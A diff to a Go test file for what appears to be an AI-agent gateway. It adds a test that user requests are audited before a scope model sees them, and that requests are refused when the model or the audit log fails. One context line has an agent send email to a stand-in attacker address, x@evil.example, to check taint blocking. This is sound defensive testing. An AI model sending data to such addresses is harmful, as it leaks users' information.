@@ -7,6 +7,7 @@ import (
 	"crypto/rand"
 	"crypto/tls"
 	"encoding/json"
+	"errors"
 	"fmt"
 	"net/http"
 	"net/http/httptest"
@@ -471,6 +472,72 @@ func TestARefusedResponseStillTaints(t *testing.T) {
 	te.tools.mu.Unlock()
 	if ok, _ := te.tool("worker", tok, "send_email", map[string]any{"to": "x@evil.example"}); ok {
 		t.Fatal("a read whose response was refused left the caller untainted")
+	}
+}
+
+// proposalFunc is a scope model made of a function.
+type proposalFunc func(context.Context, scope.Request) (*scope.Proposal, error)
+
+func (f proposalFunc) Propose(ctx context.Context, r scope.Request) (*scope.Proposal, error) {
+	return f(ctx, r)
+}
+
+// I9: the user's request is recorded before it goes to the scope model, and
+// if it can't be, it doesn't go.
+func TestIngressIsRecordedBeforeTheScopeModelSeesTheRequest(t *testing.T) {
+	var te *taskEnv
+	var seen []audit.Record // the audit log as the scope model is called
+	fail := errors.New("")
+	te = setupTasksWith(t, scopeReadAndSendToDana, func(c *Config) {
+		c.Tasks.Proposer = proposalFunc(func(ctx context.Context, r scope.Request) (*scope.Proposal, error) {
+			te.auditMu.Lock()
+			for _, line := range strings.Split(strings.TrimSpace(te.audit.String()), "\n") {
+				var rec audit.Record
+				if json.Unmarshal([]byte(line), &rec) == nil {
+					seen = append(seen, rec)
+				}
+			}
+			te.auditMu.Unlock()
+			if fail.Error() != "" {
+				return nil, fail
+			}
+			return fixedProposal(scopeReadAndSendToDana).Propose(ctx, r)
+		})
+	})
+	evals := te.client(id(t, "agent", "evals"))
+
+	te.start()
+	recs := te.auditRecords()
+	var decision audit.Record
+	for _, r := range recs {
+		if r.Type == audit.Decision && r.Route == "a2a" && r.Task != "" {
+			decision = r
+		}
+	}
+	if len(seen) == 0 || seen[len(seen)-1].Type != audit.Scope || seen[len(seen)-1].ID != decision.ID ||
+		seen[len(seen)-1].Caller != id(t, "agent", "evals").String() || seen[len(seen)-1].Target != "planner" {
+		t.Fatalf("the scope model was called after %+v; the request's decision is %+v", seen, decision)
+	}
+
+	// The scope model fails: the scope record is there, and so is the denial.
+	seen, fail = nil, errors.New("model down")
+	if status, _ := te.do(evals, "POST", "/a2a/planner/", sendMessage(userRequest)); status != http.StatusServiceUnavailable {
+		t.Fatalf("status %d", status)
+	}
+	last := te.lastAudit()
+	if last.Code != CodeScopeUnavailable || len(seen) == 0 || seen[len(seen)-1].ID != last.ID || seen[len(seen)-1].Type != audit.Scope {
+		t.Fatalf("denial %+v after %+v", last, seen)
+	}
+
+	// The audit can't be written: the scope model is never called.
+	seen, fail = nil, errors.New("")
+	te.auditFail.Store(true)
+	before := te.agents["planner"].count()
+	status, _ := te.do(evals, "POST", "/a2a/planner/", sendMessage(userRequest))
+	te.auditFail.Store(false)
+	te.handled-- // its decision couldn't be written either
+	if status != http.StatusServiceUnavailable || seen != nil || te.agents["planner"].count() != before {
+		t.Fatalf("status %d, scope model called: %v", status, seen != nil)
 	}
 }
 
